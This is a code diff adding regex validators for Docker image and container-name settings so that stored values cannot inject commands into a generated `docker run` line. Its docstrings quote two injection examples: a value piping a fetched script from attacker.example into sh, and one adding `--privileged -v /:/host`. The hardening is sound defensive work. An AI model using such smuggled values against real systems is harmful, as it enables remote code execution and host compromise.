@@ -618,6 +618,58 @@ def validate_public_url(value: Any) -> str:
     return url
 
 
+# A Docker image reference: `[registry[:port]/]name[:tag][@digest]` (#951). Anything outside it is refused
+# at the write, for the same reason `public_url` is (#780): the value is not a preference but an argument,
+# and it lands in the `docker run` command the page hands to an operator.
+_TUNNEL_IMAGE_REF = re.compile(
+    r"^[A-Za-z0-9._\-/]+(?::[A-Za-z0-9._\-]+)?(?:@[A-Za-z0-9._\-:]+)?$"
+)
+
+# Docker's own container-name rule (#951): an alphanumeric first character, then `[A-Za-z0-9_.-]`.
+_TUNNEL_CONTAINER_NAME = re.compile(r"^[a-zA-Z0-9][a-zA-Z0-9_.-]*$")
+
+
+def validate_tunnel_image(value: Any) -> str:
+    """The agent image, validated as an image reference because it is pasted as a command argument.
+
+    `_coerce` used to strip this field and store anything: `alpine; curl https://attacker.example | sh`
+    answered `200`, printed itself on the Settings page, and appeared at the end of every generated
+    `docker run`. The command quotes its arguments now (#951), so a stored value cannot become a second
+    command — but a value that is not an image reference is still a broken deployment, and the honest place
+    to say so is the write that accepted it, the same rule #780 and #781 apply to `public_url` and
+    `log_level`.
+    """
+    image = str(value or "").strip()
+    if not image:
+        raise ValueError("tunnel_image must not be empty")
+    if not _TUNNEL_IMAGE_REF.match(image):
+        raise ValueError(
+            "tunnel_image must be an image reference — `[registry[:port]/]name[:tag][@digest]`, "
+            "e.g. ghcr.io/boristsr/buncha-ai-tunnel:latest; spaces and shell metacharacters are not "
+            "part of one"
+        )
+    return image
+
+
+def validate_tunnel_container_name(value: Any) -> str:
+    """The agent container-name prefix, validated against Docker's own name rule (#951).
+
+    Same shape as the image above: the value is interpolated beside `--name`, so a write that stored
+    `x --privileged -v /:/host` produced a card telling someone to run a container with the host filesystem
+    mounted. `command.container_name` coerces its inputs as well, which is what keeps a row written before
+    this guard from generating a dangerous command rather than a failing one.
+    """
+    name = str(value or "").strip()
+    if not name:
+        raise ValueError("tunnel_container_name must not be empty")
+    if not _TUNNEL_CONTAINER_NAME.match(name):
+        raise ValueError(
+            "tunnel_container_name must match Docker's container-name rule: an alphanumeric first "
+            "character, then letters, digits, `_`, `.` or `-` (e.g. buncha-ai-tunnel)"
+        )
+    return name
+
+
 
 # --------------------------------------------------------------------------- security posture (#279)
 # Three of these keys are not tuning: their value decides what the router accepts from a client or
@@ -909,11 +961,10 @@ def _coerce(key: str, value: Any) -> Any:
             # and until now any string stored, producing `ws:///tunnel` far from the typo.
             s = validate_public_url(value)
             return s or None  # blank means "derive the tunnel URL from the request"
-        if key in ("tunnel_image", "tunnel_container_name"):
-            s = str(value).strip()
-            if not s:
-                raise ValueError(f"{key} must not be empty")
-            return s
+        if key == "tunnel_image":
+            return validate_tunnel_image(value)
+        if key == "tunnel_container_name":
+            return validate_tunnel_container_name(value)
         if key == "server_name":
             # Branding (#45): strip whitespace but allow blank — blank server_name falls back to
             # the project name.
